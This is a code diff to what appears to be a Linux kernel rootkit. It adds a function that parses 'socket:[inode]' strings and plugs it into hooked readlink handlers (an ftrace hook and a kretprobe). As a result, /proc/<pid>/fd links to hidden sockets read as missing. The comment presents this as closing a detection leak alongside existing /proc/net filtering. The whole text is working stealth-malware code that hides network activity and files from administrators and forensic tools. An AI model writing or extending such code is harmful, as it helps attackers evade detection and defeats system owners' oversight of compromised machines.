@@ -1,6 +1,33 @@
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/hiding_stat.h"
+#include "../include/audit.h"
+
+/* v8.12 (SCM-1): a hidden socket's inode leaks through /proc/<pid>/fd
+ * symlinks of NON-hidden processes that received the fd (SCM_RIGHTS or
+ * fork): readlink prints "socket:[ino]" while the matching /proc/net
+ * row is suppressed by audit.c's inode filter — the inode itself is a
+ * stable identifier that proves the hidden socket exists. Filter those
+ * symlinks the same way: "socket:[<digits>]" whose inode is in
+ * hidden_socket_inodes reads as a vanished link (-ENOENT). */
+static notrace bool is_hidden_socket_link(const char *buf)
+{
+    unsigned long ino = 0;
+    const char *p;
+
+    if (strncmp(buf, "socket:[", 8) != 0)
+        return false;
+    p = buf + 8;
+    if (*p < '0' || *p > '9')
+        return false;
+    while (*p >= '0' && *p <= '9') {
+        ino = ino * 10 + (*p - '0');
+        p++;
+    }
+    if (*p != ']' || p[1] != '\0')
+        return false;
+    return is_inode_hidden(ino);
+}
 
 static asmlinkage long (*orig_readlink)(const struct pt_regs *);
 static asmlinkage long (*orig_readlink32)(const struct pt_regs *);
@@ -50,7 +77,7 @@ static notrace long hooked_vfs_readlink(struct dentry *dentry,
     copied = strncpy_from_user(buf, buffer, PATH_MAX - 1);
     if (copied >= 0) {
         buf[PATH_MAX - 1] = '\0';
-        if (should_hide_path_kern(buf)) {
+        if (should_hide_path_kern(buf) || is_hidden_socket_link(buf)) {
             __putname(buf);
             return -ENOENT;
         }
@@ -117,7 +144,7 @@ static int nch_rl_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
     if (copied <= 0)
         return 0;               /* fault: fail-open */
     buf[copied] = '\0';
-    if (should_hide_path_kern(buf))
+    if (should_hide_path_kern(buf) || is_hidden_socket_link(buf))
         /* regs_set_return_value() absent on 3.10/4.4 — write x86_64's
          * return register directly (kretprobe handlers are x86_64-only
          * in this tree, same as sd_kallsyms_ret_handler). */
